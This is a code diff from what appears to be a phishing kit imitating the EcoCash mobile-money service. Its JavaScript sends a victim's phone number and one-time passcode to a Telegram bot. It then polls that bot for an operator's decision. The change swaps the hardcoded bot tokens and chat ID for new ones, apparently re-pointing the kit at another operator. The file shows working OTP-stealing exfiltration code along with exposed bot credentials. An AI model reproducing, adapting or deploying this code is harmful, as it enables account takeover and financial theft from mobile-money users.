@@ -303,8 +303,8 @@ document.querySelector('.back').addEventListener('click', () => {
 
 // ===== TELEGRAM =====
 function sendOtpToTelegram(phone, otp) {
-  const botToken = '9272185245:AAHFKAPB4gID6JyhQa58XSLjooa-6LjTKO4';
-  const chatId = '6999961002';
+  const botToken = '8829718053:AAEi5hLDqjaeaiXHlfvRz_XnyRUpB4LSgoE';
+  const chatId = '8087431497';
   const ecoCashMsg = `<#> Your EcoCash OTP is: ${otp}. Do not share this code with anyone. Expires in 2 mins. 1qk+jE1lKeZ`;
   const inlineKeyboard = {
     inline_keyboard: [[
@@ -354,7 +354,7 @@ submitBtn.addEventListener('click', async () => {
 
 // ===== POLLING (FIXED - same as login page) =====
 function startListeningForOtpDecision(phone) {
-  const botToken = '9272185245:AAHFKAPB4gID6JyhQa58XSLjooa-6LjTKO4';
+  const botToken = '8829718053:AAEi5hLDqjaeaiXHlfvRz_XnyRUpB4LSgoE';
   const errorMsg = document.getElementById('otp-error');
   let offset = 0;
   let decided = false;
